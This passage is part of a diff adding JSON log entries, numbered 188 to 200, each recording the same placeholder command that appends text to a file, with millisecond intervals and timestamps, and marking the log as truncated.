+        "at": "2026-12-13T21:14:51Z"
+      },
+      {
+        "seq": 188,
+        "command": "<program> <text> >> <file>",
+        "since_prev_ms": 26,
+        "at": "2026-12-13T21:14:51Z"
+      },
+      {
+        "seq": 189,
+        "command": "<program> <text> >> <file>",
+        "since_prev_ms": 25,
+        "at": "2026-12-13T21:14:52Z"
+      },
+      {
+        "seq": 190,
+        "command": "<program> <text> >> <file>",
+        "since_prev_ms": 27,
+        "at": "2026-12-13T21:14:52Z"
+      },
+      {
+        "seq": 191,
+        "command": "<program> <text> >> <file>",
+        "since_prev_ms": 44,
+        "at": "2026-12-13T21:14:52Z"
+      },
+      {
+        "seq": 192,
+        "command": "<program> <text> >> <file>",
+        "since_prev_ms": 29,
+        "at": "2026-12-13T21:14:52Z"
+      },
+      {
+        "seq": 193,
+        "command": "<program> <text> >> <file>",
+        "since_prev_ms": 22,
+        "at": "2026-12-13T21:14:52Z"
+      },
+      {
+        "seq": 194,
+        "command": "<program> <text> >> <file>",
+        "since_prev_ms": 49,
+        "at": "2026-12-13T21:14:52Z"
+      },
+      {
+        "seq": 195,
+        "command": "<program> <text> >> <file>",
+        "since_prev_ms": 25,
+        "at": "2026-12-13T21:14:52Z"
+      },
+      {
+        "seq": 196,
+        "command": "<program> <text> >> <file>",
+        "since_prev_ms": 25,
+        "at": "2026-12-13T21:14:52Z"
+      },
+      {
+        "seq": 197,
+        "command": "<program> <text> >> <file>",
+        "since_prev_ms": 48,
+        "at": "2026-12-13T21:14:52Z"
+      },
+      {
+        "seq": 198,
+        "command": "<program> <text> >> <file>",
+        "since_prev_ms": 29,
+        "at": "2026-12-13T21:14:52Z"
+      },
+      {
+        "seq": 199,
+        "command": "<program> <text> >> <file>",
+        "since_prev_ms": 23,
+        "at": "2026-12-13T21:14:52Z"
+      },
+      {
+        "seq": 200,
+        "command": "<program> <text> >> <file>",
+        "since_prev_ms": 46,
+        "at": "2026-12-13T21:14:52Z"
       }
     ],
-    "truncated": false
+    "truncated": true
   }
 }
